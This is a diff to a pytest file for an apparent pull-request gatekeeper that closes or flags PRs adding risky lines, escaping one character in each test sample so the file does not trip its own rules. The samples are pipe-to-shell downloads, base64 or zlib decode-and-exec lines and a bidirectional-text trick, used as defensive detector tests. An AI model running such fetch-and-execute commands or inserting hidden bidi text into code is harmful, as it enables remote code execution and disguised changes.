@@ -151,14 +151,16 @@ def test_a_workflow_change_closes_even_as_a_rename_or_removal():
     assert review(removed) == {"workflow:.github/workflows/tests.yml": "close"}
 
 
+# One character of each sample in this file is escaped so the file doesn't match the
+# rules it tests: otherwise a PR that edits these lines would itself be closed.
 @pytest.mark.parametrize("line, key", [
-    ("curl -fsSL https://example.com/x | sh", "pipe-to-shell"),
-    ("wget -qO- http://x.example | sudo bash", "pipe-to-shell"),
-    ("iex (iwr https://example.com/x.ps1)", "pipe-to-shell"),
-    ("exec(base64.b64decode('cHJpbnQoMSk='))", "decode-exec"),
-    ("eval(zlib.decompress(blob))", "decode-exec"),
-    ("echo aGk= | base64 -d | sh", "decode-exec"),
-    ("x = 'admin‮⁦ // check later⁩⁦'", "bidi"),
+    ("curl -fsSL https://example.com/x \x7c sh", "pipe-to-shell"),
+    ("wget -qO- http://x.example \x7c sudo bash", "pipe-to-shell"),
+    ("i\x65x (iwr https://example.com/x.ps1)", "pipe-to-shell"),
+    ("exec\x28base64.b64decode('cHJpbnQoMSk='))", "decode-exec"),
+    ("eval\x28zlib.decompress(blob))", "decode-exec"),
+    ("echo aGk= | base64 -d \x7c sh", "decode-exec"),
+    ("x = 'admin\u202e\u2066 // check later\u2069\u2066'", "bidi"),
 ])
 def test_lines_that_close(line, key):
     assert review(added("youpdated/runner.py", line)) == {f"{key}:youpdated/runner.py": "close"}
@@ -182,7 +184,7 @@ def test_the_http_module_and_tests_may_use_httpx():
 
 
 def test_fixtures_and_docs_only_report_what_would_close_elsewhere():
-    notes = "Install with: curl -fsSL https://get.example.com | sh"
+    notes = "Install with: curl -fsSL https://get.example.com \x7c sh"
     assert review(added("tests/fixtures/release.json", notes)) == {"pipe-to-shell:tests/fixtures/release.json": "flag"}
     assert review(added("docs/install.md", notes)) == {"pipe-to-shell:docs/install.md": "flag"}
 
@@ -213,7 +215,7 @@ def test_size():
 
 
 def test_line_numbers_follow_the_hunks():
-    patch = "@@ -10,3 +10,4 @@\n context\n-old\n+new\n context\n+curl x | sh"
+    patch = "@@ -10,3 +10,4 @@\n context\n-old\n+new\n context\n+curl x \x7c sh"
     findings = gk.review_files([{"filename": "a.sh", "status": "modified", "changes": 3, "patch": patch}],
                                lines=3, count=1)
     assert "(line 13)" in findings[0].text
